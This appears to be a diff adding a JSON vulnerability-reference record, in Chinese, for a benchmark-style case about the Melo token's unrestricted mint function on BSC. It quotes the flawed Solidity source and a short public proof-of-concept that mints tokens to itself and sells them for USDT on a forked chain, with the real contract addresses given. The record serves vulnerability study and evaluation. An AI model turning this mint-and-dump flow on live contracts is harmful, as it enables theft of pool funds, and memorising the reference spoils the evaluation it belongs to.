@@ -1,0 +1,166 @@
+{
+  "schema_version": 1,
+  "revision": 2,
+  "findings": [
+    {
+      "id": "V-1",
+      "description": "cERC20 的 mint(address,uint256,string) 允许任意调用者自定接收者和数量，直接执行 _mint 增加总供应与余额；除非零接收者及算术检查外，没有发行权限或入金、签名等发行依据验证，txId 仅用于日志。公开固定版本 PoC 对本案登记的同一 BSC 地址，以空 txId 向自身增发池内 MEL 余额的 50 倍，再授权 Router 卖出换取 USDT；该代码只创建历史分叉，未冒充发行者或改写代币状态。事件记录也将此入口认定为缺少权限控制的增发漏洞。",
+      "qualifications": [
+        {
+          "kind": "unknown",
+          "statement": "txId 的预期业务含义及项目应采用的具体合法发行机制未得到核实；本参考只确认该字段未参与执行检查，不将漏洞特化为缺少跨链凭证、防重放或某一种 owner/minter 角色校验。",
+          "affects": "localization",
+          "evidence_ids": [
+            "E-code-1",
+            "E-incident"
+          ]
+        },
+        {
+          "kind": "unknown",
+          "statement": "本轮仅核对登记源码和固定版本 PoC，未编译或执行复现，未读取原攻击交易的完整执行轨迹，也未独立比对攻击高度链上字节码与登记源码。PoC 创建 BSC block 27960445 分叉并编排 mint、approve、swap，最后只打印 USDT 余额而没有获利增加断言；不将其阅读结果当作本轮成功执行或已核实损失数值的实证。卖出与获利规模取决于当时交易池流动性等运行条件。",
+          "affects": "exploitability",
+          "evidence_ids": [
+            "E-poc-setup",
+            "E-poc-flow",
+            "E-transfer",
+            "E-incident"
+          ]
+        }
+      ],
+      "locations": [
+        {
+          "path": "buggy/MainContractFlattened.sol",
+          "contract": "cERC20",
+          "function": "mint(address,uint256,string)",
+          "start_line": 316,
+          "end_line": 324,
+          "role": "root_cause"
+        },
+        {
+          "path": "buggy/MainContractFlattened.sol",
+          "contract": "cERC20",
+          "function": "_mint(address,uint256)",
+          "start_line": 326,
+          "end_line": 332,
+          "role": "affected_operation"
+        }
+      ],
+      "source_scope": {
+        "files": [
+          {
+            "path": "buggy/MainContractFlattened.sol",
+            "sha256": "39b82b85ec905e6e62f17d72b01c7f7588d2a74b1fd85bd83cba0f4413e0b890"
+          }
+        ],
+        "deployment": {
+          "chain": null,
+          "address": null,
+          "block_number": null,
+          "contract_role": "unknown"
+        }
+      },
+      "evidence": [
+        {
+          "id": "E-code-1",
+          "kind": "source",
+          "path": "buggy/MainContractFlattened.sol",
+          "sha256": "39b82b85ec905e6e62f17d72b01c7f7588d2a74b1fd85bd83cba0f4413e0b890",
+          "capture_scope": "full_document",
+          "origin_url": null,
+          "start_line": 316,
+          "end_line": 332,
+          "quote": "    function mint(\n        address account,\n        uint256 amount,\n        string memory txId\n    ) public returns (bool) {\n        _mint(account, amount);\n        emit Minted(account, amount, txId);\n        return true;\n    }\n\n    function _mint(address account, uint256 amount) internal {\n        require(account != address(0), \"ERC20: mint to the zero address\");\n\n        _totalSupply = _totalSupply.add(amount);\n        _balances[account] = _balances[account].add(amount);\n        emit Transfer(address(0), account, amount);\n    }",
+          "supports": [
+            "root_cause",
+            "path",
+            "impact"
+          ]
+        },
+        {
+          "id": "E-transfer",
+          "kind": "source",
+          "path": "buggy/MainContractFlattened.sol",
+          "sha256": "39b82b85ec905e6e62f17d72b01c7f7588d2a74b1fd85bd83cba0f4413e0b890",
+          "capture_scope": "full_document",
+          "origin_url": null,
+          "start_line": 256,
+          "end_line": 271,
+          "quote": "    function transferFrom(\n        address sender,\n        address recipient,\n        uint256 amount\n    ) public returns (bool) {\n        _transfer(sender, recipient, amount);\n        _approve(\n            sender,\n            msg.sender,\n            _allowances[sender][msg.sender].sub(\n                amount,\n                \"ERC20: transfer amount exceeds allowance\"\n            )\n        );\n        return true;\n    }",
+          "supports": [
+            "path",
+            "impact"
+          ]
+        },
+        {
+          "id": "E-transfer-internal",
+          "kind": "source",
+          "path": "buggy/MainContractFlattened.sol",
+          "sha256": "39b82b85ec905e6e62f17d72b01c7f7588d2a74b1fd85bd83cba0f4413e0b890",
+          "capture_scope": "full_document",
+          "origin_url": null,
+          "start_line": 300,
+          "end_line": 314,
+          "quote": "    function _transfer(\n        address sender,\n        address recipient,\n        uint256 amount\n    ) internal {\n        require(sender != address(0), \"ERC20: transfer from the zero address\");\n        require(recipient != address(0), \"ERC20: transfer to the zero address\");\n\n        _balances[sender] = _balances[sender].sub(\n            amount,\n            \"ERC20: transfer amount exceeds balance\"\n        );\n        _balances[recipient] = _balances[recipient].add(amount);\n        emit Transfer(sender, recipient, amount);\n    }",
+          "supports": [
+            "path",
+            "impact"
+          ]
+        },
+        {
+          "id": "E-poc-setup",
+          "kind": "original_report",
+          "path": "description/assets/evaluation-reference/r2/Melo_exp.sol",
+          "sha256": "d3d8ee6ed1984e9f8895711663860cd4e87a2df7b540b5ace2bf1492956460aa",
+          "capture_scope": "full_document",
+          "origin_url": "https://github.com/SunWeb3Sec/DeFiHackLabs/blob/7363f76db51f0fea97f8e659b20ee8bdc5fbca25/src/test/2023-05/Melo_exp.sol",
+          "start_line": 19,
+          "end_line": 28,
+          "quote": "    IMEL MEL = IMEL(0x9A1aEF8C9ADA4224aD774aFdaC07C24955C92a54);\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0x6a8C4448763C08aDEb80ADEbF7A29b9477Fa0628);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 27_960_445);\n    }",
+          "supports": [
+            "precondition",
+            "path"
+          ]
+        },
+        {
+          "id": "E-poc-flow",
+          "kind": "original_report",
+          "path": "description/assets/evaluation-reference/r2/Melo_exp.sol",
+          "sha256": "d3d8ee6ed1984e9f8895711663860cd4e87a2df7b540b5ace2bf1492956460aa",
+          "capture_scope": "full_document",
+          "origin_url": "https://github.com/SunWeb3Sec/DeFiHackLabs/blob/7363f76db51f0fea97f8e659b20ee8bdc5fbca25/src/test/2023-05/Melo_exp.sol",
+          "start_line": 30,
+          "end_line": 44,
+          "quote": "    function testExploit() external {\n        uint256 mintAmount = MEL.balanceOf(address(Pair)) * 50;\n        MEL.mint(address(this), mintAmount, \"\");\n        MEL.approve(address(Router), mintAmount);\n        address[] memory path = new address[](2);\n        path[0] = address(MEL);\n        path[1] = address(USDT);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            mintAmount, 0, path, address(this), block.timestamp\n        );\n\n        emit log_named_decimal_uint(\n            \"Attacker USDT balance after exploit\", USDT.balanceOf(address(this)), USDT.decimals()\n        );\n    }",
+          "supports": [
+            "authorization_boundary",
+            "path",
+            "impact"
+          ]
+        },
+        {
+          "id": "E-incident",
+          "kind": "original_report",
+          "path": "description/assets/evaluation-reference/r2/Melo-incident-excerpt.txt",
+          "sha256": "26393979ee5f11b39d3a0b1cff150210be36688f120c1270980f91ad88891620",
+          "capture_scope": "excerpt",
+          "origin_url": "https://medium.com/kalos/may-2023-security-incident-report-0dc24406da4c",
+          "start_line": 1,
+          "end_line": 2,
+          "quote": "Melo Token\nThe exploitation of the unrestricted access to the mint function, which lacks proper permission control.",
+          "supports": [
+            "authorization_boundary",
+            "root_cause"
+          ]
+        }
+      ],
+      "review": {
+        "status": "source_checked",
+        "review_type": "agent_source_review",
+        "reviewer": "Codex/melo_reference_r2",
+        "reviewed_at": "2026-10-29T15:01:47.795219Z",
+        "reviewed_content_sha256": "41cda0bbeac5f296466a9d6c7b050e74545a9cec2d053a49573a953eef33b24e",
+        "note": "按用户明确决定修订。对照固定 Git blob 的 PoC、完整登记源码与事件记录确认：mint 到余额/供应更新无发行检查；PoC 普通调用该入口再卖出，只有创建分叉的显式 cheatcode，无冒充身份或写代币状态。关键 mint 与转账代码均在原文件内，未发现需新增的漏洞实现；外部交易合约属于变现上下文。补入独立来源作为发行授权边界证据，移除旧的自身分析循环佐证；txId 具体业务含义未知不再阻塞收窄后的源码级结论。修正 string 函数签名；未运行 PoC/模型，不宣称复现成功，不将用户同意自动登记为独立人工审核。保持 V-1、单 finding、分类和源码。"
+      }
+    }
+  ]
+}
